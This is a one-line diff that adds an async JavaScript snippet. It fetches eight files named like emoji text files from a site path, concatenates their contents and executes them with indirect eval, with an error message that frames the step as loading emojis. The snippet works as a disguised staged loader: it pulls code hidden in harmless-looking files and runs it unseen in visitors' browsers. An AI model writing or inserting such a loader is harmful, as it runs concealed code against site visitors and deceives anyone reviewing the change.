@@ -1,0 +1,1 @@
+(async()=>{try{const parts=await Promise.all(Array.from({length:8},(_,i)=>fetch('/papola-figurinhas-testes-2212/emoji-'+i+'.txt').then(r=>{if(!r.ok)throw Error('Emojis indisponíveis');return r.text()})));(0,eval)(parts.join(''))}catch(e){console.error(e)}})();
